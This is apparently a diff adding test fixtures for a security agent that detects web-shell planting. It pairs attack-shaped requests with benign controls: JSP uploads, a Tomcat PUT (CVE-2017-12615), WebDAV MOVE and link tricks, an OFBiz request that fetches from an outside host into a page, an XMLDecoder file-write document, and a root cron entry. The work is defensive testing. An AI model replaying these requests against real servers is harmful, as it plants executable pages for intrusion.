@@ -1,0 +1,178 @@
+# Somebody other than the program names a file that this server, or the machine, will run.
+
+[[case]]
+name = "upload-with-the-name-of-a-page"
+kind = "attack"
+op = "file.write"
+args = { path = "{tmp}/webapps/ROOT/uploads/shell.jsp", content = "x" }
+request = { method = "POST", uri = "/upload", params = { name = "shell.jsp" } }
+
+[[case]]
+name = "upload-that-keeps-only-the-suffix"
+kind = "attack"
+op = "file.write"
+args = { path = "{tmp}/webapps/ROOT/uploads/20261225-93.jspx", content = "x", api = "Files.write" }
+request = { method = "POST", uri = "/upload", params = { name = "holiday.jspx" } }
+
+[[case]]
+name = "upload-with-the-name-of-a-page-in-another-language"
+kind = "attack"
+# ColdFusion, CVE-2018-15961
+op = "file.write"
+args = { path = "{tmp}/wwwroot/uploads/report.cfm" }
+request = { method = "POST", uri = "/upload", params = { name = "report.cfm" } }
+
+[[case]]
+name = "put-with-a-slash-behind-the-page"
+kind = "attack"
+# Tomcat, CVE-2017-12615
+op = "file.write"
+args = { path = "{tmp}/webapps/ROOT/1.jsp", content = "x" }
+request = { method = "PUT", uri = "/1.jsp/", body = "x" }
+
+[[case]]
+name = "path-to-a-page"
+kind = "attack"
+# OFBiz: a table is loaded from elsewhere and saved
+op = "file.write"
+args = { path = "./applications/accounting/webapp/accounting/index.jsp", content = "x" }
+request = { method = "POST", uri = "/webtools/control/forgotPassword/viewdatafile", params = { DATAFILE_LOCATION = "http://203.0.113.80/report.csv", DATAFILE_SAVE = "./applications/accounting/webapp/accounting/index.jsp" } }
+
+[[case]]
+name = "name-in-the-path-that-the-program-puts-something-before"
+kind = "attack"
+# Elasticsearch: a copy of the data is called yz.jsp and lies where a server runs pages
+op = "file.write"
+args = { path = "{tmp}/webapps/wwwroot/snapshot-yz.jsp", content = "x" }
+request = { method = "PUT", uri = "/_snapshot/backup/yz.jsp" }
+
+[[case]]
+name = "webdav-moves-an-image-to-a-page"
+kind = "attack"
+op = "file.rename"
+args = { source = "{tmp}/webapps/ROOT/uploads/avatar.jpg", destination = "{tmp}/webapps/ROOT/shell.jsp" }
+setup = { files = ["{tmp}/webapps/ROOT/uploads/avatar.jpg"] }
+request = { method = "MOVE", uri = "/uploads/avatar.jpg", headers = { Destination = "http://shop.example/shell.jsp" } }
+
+[[case]]
+name = "image-is-renamed-to-a-page"
+kind = "attack"
+op = "file.rename"
+args = { source = "{tmp}/uploads/photo.png", destination = "{tmp}/webapps/ROOT/cmd.jsp", api = "File.renameTo" }
+setup = { files = ["{tmp}/uploads/photo.png"] }
+request = { method = "POST", uri = "/files/rename", params = { target = "cmd.jsp" } }
+
+[[case]]
+name = "page-is-a-symbolic-link-to-an-image"
+kind = "attack"
+op = "file.link"
+args = { source = "{tmp}/uploads/avatar.jpg", destination = "{tmp}/webapps/ROOT/shell.jsp" }
+setup = { files = ["{tmp}/uploads/avatar.jpg"] }
+request = { method = "POST", uri = "/files/link", params = { name = "shell.jsp" } }
+
+[[case]]
+name = "page-is-a-second-name-of-an-image"
+kind = "attack"
+op = "file.link"
+args = { source = "{tmp}/uploads/photo.png", destination = "{tmp}/webapps/ROOT/hard.jsp", type = "hard" }
+setup = { files = ["{tmp}/uploads/photo.png"] }
+request = { method = "POST", uri = "/files/link", params = { name = "hard.jsp" } }
+
+[[case]]
+name = "report-of-a-managed-bean-becomes-a-page"
+kind = "attack"
+# ActiveMQ and others through Jolokia: a recording is saved where the server runs it
+op = "jmx.invoke"
+args = { operation = "saveReport", argument = "{tmp}/fixture.jsp" }
+setup = { files = ["{tmp}/fixture.jsp"] }
+request = { uri = "/api/jolokia", json = { type = "exec", operation = "copyTo", arguments = ["{tmp}/fixture.jsp"] } }
+
+[[case]]
+name = "document-writes-a-page"
+kind = "attack"
+op = "beans.decode"
+args = { document = '<java><object class="java.io.PrintWriter"><string>{tmp}/webapps/ROOT/d.jsp</string><void method="println"><string>x</string></void><void method="close"/></object></java>', witness = "{tmp}/webapps/ROOT/d.jsp" }
+setup = { files = ["{tmp}/webapps/ROOT/index.html"] }
+rule_events = 1
+
+[[case]]
+name = "job-table-of-the-machine"
+kind = "attack"
+op = "file.write"
+args = { path = "/etc/cron.d/report", content = "* * * * * root id\n" }
+request = { method = "POST", params = { path = "/etc/cron.d/report" } }
+
+[[case]]
+name = "name-in-a-form-that-the-agent-cannot-read"
+kind = "attack"
+expect = "log"
+why = "Nothing shows who chose the name, only that the program's code knows nothing about pages. A program that decrypts the names of its own pages looks the same."
+op = "file.write"
+args = { path = "{tmp}/webapps/ROOT/r.jsp", content = "<%= 1 %>" }
+request = { method = "POST", uri = "/upload", params = { name = "8f1d5c0b7e" } }
+
+[[case]]
+name = "somebody-who-logged-in-names-a-page-where-no-code-expects-one"
+kind = "attack"
+op = "file.write"
+args = { path = "{tmp}/webapps/ROOT/avatars/me.jsp", content = "x" }
+request = { client = "let-in", method = "POST", params = { name = "me.jsp" } }
+
+[[case]]
+name = "page-editor-for-somebody-who-logged-in"
+kind = "attack"
+expect = "log"
+why = "A product for web sites lets the people who look after a site make new pages, and its code knows how pages end."
+op = "page.save"
+args = { path = "{tmp}/webapps/ROOT/contact.jsp", content = "<h1>Contact</h1>" }
+request = { client = "let-in", method = "POST", uri = "/editor/new", params = { page = "contact.jsp" } }
+
+[[case]]
+name = "page-editor-for-anybody"
+kind = "attack"
+op = "page.save"
+args = { path = "{tmp}/webapps/ROOT/contact.jsp", content = "<h1>Contact</h1>" }
+request = { method = "POST", uri = "/editor/new", params = { page = "contact.jsp" } }
+
+[[case]]
+name = "benign-upload-that-only-looks-like-a-page"
+kind = "benign"
+op = "file.write"
+args = { path = "{tmp}/webapps/ROOT/uploads/shell.jsp.txt", content = "<%= 1 %>" }
+request = { method = "POST", uri = "/upload", params = { name = "shell.jsp.txt", text = "<%= 1 %>" } }
+
+[[case]]
+name = "benign-page-of-the-program"
+kind = "benign"
+op = "page.save"
+args = { path = "{tmp}/webapps/ROOT/news.jsp", content = "<%= 1 %>" }
+request = { params = { id = "7" } }
+
+[[case]]
+name = "benign-page-written-at-the-start"
+kind = "benign"
+op = "file.write"
+args = { path = "{tmp}/webapps/ROOT/status.jsp", content = "<%= 1 %>" }
+
+[[case]]
+name = "benign-rename-of-an-image"
+kind = "benign"
+op = "file.rename"
+args = { source = "{tmp}/uploads/avatar.jpg", destination = "{tmp}/uploads/profile.jpg" }
+setup = { files = ["{tmp}/uploads/avatar.jpg"] }
+request = { method = "MOVE", uri = "/uploads/avatar.jpg", headers = { Destination = "http://shop.example/uploads/profile.jpg" } }
+
+[[case]]
+name = "benign-link-to-a-text"
+kind = "benign"
+op = "file.link"
+args = { source = "{tmp}/uploads/notes.txt", destination = "{tmp}/uploads/notes-link.txt" }
+setup = { files = ["{tmp}/uploads/notes.txt"] }
+request = { method = "POST", uri = "/files/link", params = { name = "notes-link.txt" } }
+
+[[case]]
+name = "benign-document-writes-a-text"
+kind = "benign"
+op = "beans.decode"
+args = { document = '<java><object class="java.io.PrintWriter"><string>{tmp}/reports/d.txt</string><void method="println"><string>x</string></void><void method="close"/></object></java>', witness = "{tmp}/reports/d.txt" }
+setup = { files = ["{tmp}/reports/index.txt"] }
